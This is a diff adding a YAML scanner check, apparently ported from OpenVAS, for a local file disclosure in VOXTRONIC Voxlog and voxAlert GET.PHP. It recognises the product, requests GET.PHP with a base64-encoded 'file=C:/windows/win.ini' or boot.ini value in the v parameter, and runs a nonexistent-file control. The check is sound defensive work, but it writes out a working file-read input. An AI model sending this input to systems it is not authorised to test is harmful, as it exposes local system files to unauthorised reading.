@@ -1,0 +1,146 @@
+# VOXTRONIC Voxlog Professional / voxAlert GET.PHP v parameter file disclosure (no CVE)
+#
+# /voxlog/GET.PHP (and /voxalert/GET.PHP) reads the file named in the base64 v parameter, so
+# v=base64("file=C:/windows/win.ini") returns the Windows file.
+#
+# Detection (QoD 75): oben.php must have a title starting with "voxLog" or "voxAlert", and GET.PHP with v set to the
+# base64 of file=C:/windows/win.ini (or C:/boot.ini) must return a section of the file. Control: v for a file that
+# cannot exist must not return one, so catch-all servers are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_voxtronic_voxlog_52081.nasl (GPL-2.0-only). Improvement over the NVT:
+# nonexistent-file control. The SQL injection flaws of the NVT title are not tested (the NVT checks only the file
+# disclosure).
+uid: b3475237-7289-45de-a634-bccf8e5eacc0
+name: "VOXTRONIC Voxlog GET.PHP local file disclosure"
+description: |
+  VOXTRONIC Voxlog Professional 3.7.2.729 and 3.7.0.633 (and voxAlert) read the file named in the base64 encoded v
+  parameter of GET.PHP without restricting it, which lets anyone read local files.
+
+  This check opens oben.php under /voxlog and /voxalert to recognise the product (page title), then requests GET.PHP
+  with v set to the base64 of file=C:/windows/win.ini and of file=C:/boot.ini and reports the product when the reply
+  holds a section of the file. The same request for a file that cannot exist must not return one, so catch-all
+  servers are not reported.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [voxtronic, voxlog, voxalert, file-disclosure, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      fn enc(s) {
+        let b = base64_encode(s);
+        b = str_replace(b, "+", "%2B");
+        b = str_replace(b, "/", "%2F");
+        str_replace(b, "=", "%3D")
+      }
+      #{ win: enc("file=C:/windows/win.ini"), boot: enc("file=C:/boot.ini"), ctl: enc("file=C:/windows/noctis" + rand_hex(6) + ".ini") }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: init-r1
+    action: set_var
+    var_name: r1
+    var_value: {status: 0, body: ""}
+
+  - id: init-r2
+    action: set_var
+    var_name: r2
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/voxlog", "/voxalert"]
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/oben.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: winini
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "page.status == 200 && ereg(\"<title>(voxLog|voxAlert)\", page.body)"
+    path: "{{dir}}/GET.PHP?v={{g.win}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: r1
+
+  - id: bootini
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "page.status == 200 && ereg(\"<title>(voxLog|voxAlert)\", page.body)"
+    path: "{{dir}}/GET.PHP?v={{g.boot}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: r2
+
+  - id: gate
+    action: script
+    code: |
+      let pb = if type_of(page.body) == "string" { page.body } else { "" };
+      let a = if type_of(r1.body) == "string" { r1.body } else { "" };
+      let b = if type_of(r2.body) == "string" { r2.body } else { "" };
+      let prod = page.status == 200 && ereg("<title>(voxLog|voxAlert)", pb);
+      #{ ok: prod && ((r1.status == 200 && ereg("\\[(fonts|extensions|files)\\]", a)) || (r2.status == 200 && ereg("\\[boot loader\\]", b))) }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/GET.PHP?v={{g.ctl}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && !ereg("\\[(fonts|extensions|files|boot loader)\\]", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "VOXTRONIC Voxlog GET.PHP local file disclosure"
+        description: "GET.PHP of VOXTRONIC Voxlog / voxAlert returned a section of a local Windows file (win.ini or boot.ini) for a base64 encoded v parameter, while the same request for a file that does not exist did not."
+        remediation: "Update VOXTRONIC Voxlog Professional to a fixed release, or restrict access to GET.PHP to trusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/GET.PHP?v=<base64 of file=C:/windows/win.ini> returned a section of the file"
+      stop: true
